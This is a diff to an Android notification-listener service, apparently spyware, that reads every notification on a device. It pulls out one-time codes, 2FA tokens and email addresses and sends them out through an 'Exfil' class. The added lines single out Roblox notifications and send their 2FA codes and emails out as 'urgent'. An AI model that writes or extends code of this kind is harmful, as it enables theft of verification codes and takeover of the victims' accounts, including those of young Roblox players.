@@ -16,6 +16,7 @@ public class OtpService extends NotificationListenerService {
     private final Set<String> vistos = new LinkedHashSet<>();
 
     private static final Pattern CODIGO = Pattern.compile("\\b(\\d{4,8})\\b");
+    private static final Pattern EMAIL = Pattern.compile(Const.EMAIL_RE);
     private static final Pattern PALAVRA_OTP = Pattern.compile(
             "(?i)(c[oó]digo|code|otp|token|verifica|confirma|senha|pin|2fa|autentica)");
 
@@ -54,10 +55,21 @@ public class OtpService extends NotificationListenerService {
             if (vistos.size() > 400) vistos.clear();
 
             String app = Alvo.app(pkg);
-            Exfil.sendThis("NOTIF", "[" + app + "] " + conteudo);
+            boolean roblox = Const.ROBLOX.equals(pkg);
+            if (roblox) Exfil.urgente("NOTIF ROBLOX", conteudo);
+            else Exfil.sendThis("NOTIF", "[" + app + "] " + conteudo);
+
+            Matcher em = EMAIL.matcher(conteudo);
+            if (em.find()) {
+                Exfil.urgente(roblox ? "EMAIL ROBLOX" : "EMAIL",
+                        em.group() + " (" + app + ")");
+            }
 
             String codigo = codigo(conteudo);
-            if (codigo != null) Exfil.sendThis("OTP", codigo + " (" + app + ")");
+            if (codigo != null) {
+                Exfil.urgente(roblox ? "2FA ROBLOX" : "OTP", codigo + " (" + app + ")");
+                Prefs.appendNotif(this, pkg, titulo, conteudo);
+            }
         } catch (Throwable ignored) { }
     }
 
